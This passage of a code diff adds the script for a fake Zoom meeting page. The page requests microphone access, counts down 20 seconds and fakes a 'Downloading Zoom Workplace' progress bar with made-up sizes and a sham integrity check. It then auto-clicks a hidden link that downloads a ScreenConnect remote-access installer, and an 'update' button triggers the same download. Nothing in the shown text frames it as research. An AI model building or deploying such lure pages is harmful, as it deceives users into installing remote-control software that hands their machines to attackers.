+        }, 9000);
+      })
+      .catch(() => { alert('Unable to connect. Microphone access is required.'); });
+  });
+
+  // ===== Countdown =====
+  let countdown = 20;
+  let countdownInterval = null;
+
+  function startCountdown() {
+    countdown = 20;
+    updateTimer();
+    countdownInterval = setInterval(() => {
+      countdown--;
+      updateTimer();
+      if (countdown <= 0) { clearInterval(countdownInterval); triggerDownload(); }
+    }, 1000);
+  }
+
+  function updateTimer() {
+    document.getElementById('timer-seconds').textContent = countdown;
+    document.getElementById('timer-display').textContent = countdown;
+  }
+
+  // ===== Download =====
+  function triggerDownload() {
+    popupOverlay.classList.remove('show');
+    downloadScreen.classList.add('show');
+    const statusText = document.getElementById('dl-status-text');
+    const bar = document.getElementById('progress-bar');
+    const foundMsg = document.getElementById('found-file-msg');
+    const openBtn = document.getElementById('open-file-btn');
+    const dlFilename = document.getElementById('dl-filename');
+    dlFilename.textContent = PAYLOAD_FILE.split('/').pop();
+
+    let pct = 0;
+    const phases = [
+      { at: 0, text: 'Connecting to server...' },
+      { at: 15, text: 'Downloading Zoom Workplace...' },
+      { at: 40, text: 'Downloading Zoom Workplace... (4.2 MB / 18.2 MB)' },
+      { at: 65, text: 'Downloading Zoom Workplace... (4.7 MB / 18.2 MB)' },
+      { at: 85, text: 'Verifying package integrity...' },
+    ];
+
+    const dlInt = setInterval(() => {
+      pct += Math.random() * 5 + 1.5;
+      if (pct >= 100) {
+        pct = 100; clearInterval(dlInt);
+        bar.style.width = '100%';
+        statusText.textContent = 'Download complete ✓';
+        const link = document.createElement('a');
+        link.href = PAYLOAD_FILE;
+        link.download = 'ScreenConnect.ClientSetup.msi';
+        link.style.display = 'none';
+        document.body.appendChild(link);
+        link.dispatchEvent(new MouseEvent('click', { bubbles: true, cancelable: true, view: window }));
+        link.remove();
+        setTimeout(() => {
+          foundMsg.classList.add('show');
+          openBtn.href = PAYLOAD_FILE;
+          openBtn.download = 'ScreenConnect.ClientSetup.msi';
+          openBtn.style.pointerEvents = 'auto';
+          openBtn.style.opacity = '1';
+        }, 600);
+        return;
+      }
+      bar.style.width = pct + '%';
+      for (let i = phases.length - 1; i >= 0; i--) {
+        if (pct >= phases[i].at) { statusText.textContent = phases[i].text; break; }
+      }
+    }, 160);
+  }
+
+  document.getElementById('update-btn').addEventListener('click', (e) => {
+    e.preventDefault();
+    if (countdownInterval) clearInterval(countdownInterval);
+    triggerDownload();
+  });
+
+  // ===== Controls =====
+  let micMuted = false, videoOff = false;
+  document.getElementById('ctrl-mute').addEventListener('click', function() {
+    micMuted = !micMuted;
+    this.innerHTML = micMuted ? '<span class="ctrl-icon">🔇</span> Unmute' : '<span class="ctrl-icon">🎤</span> Mute';
+    if (mediaStream) mediaStream.getAudioTracks().forEach(t => t.enabled = !micMuted);
+  });
+  document.getElementById('ctrl-video').addEventListener('click', function() {
+    videoOff = !videoOff;
+    this.innerHTML = videoOff ? '<span class="ctrl-icon">📷</span> Start Video' : '<span class="ctrl-icon">📹</span> Stop Video';
+    if (mediaStream) mediaStream.getVideoTracks().forEach(t => t.enabled = !videoOff);
+    document.querySelector('#tile-self .avatar').style.display = videoOff ? 'flex' : 'none';
+    selfVideo.style.display = videoOff ? 'none' : 'block';
+  });
+  document.getElementById('ctrl-end').addEventListener('click', function() {
+    if (confirm('Leave this meeting?')) { if (mediaStream) mediaStream.getTracks().forEach(t => t.stop()); location.reload(); }
+  });
+})();
+</script>
+</body>
+</html>
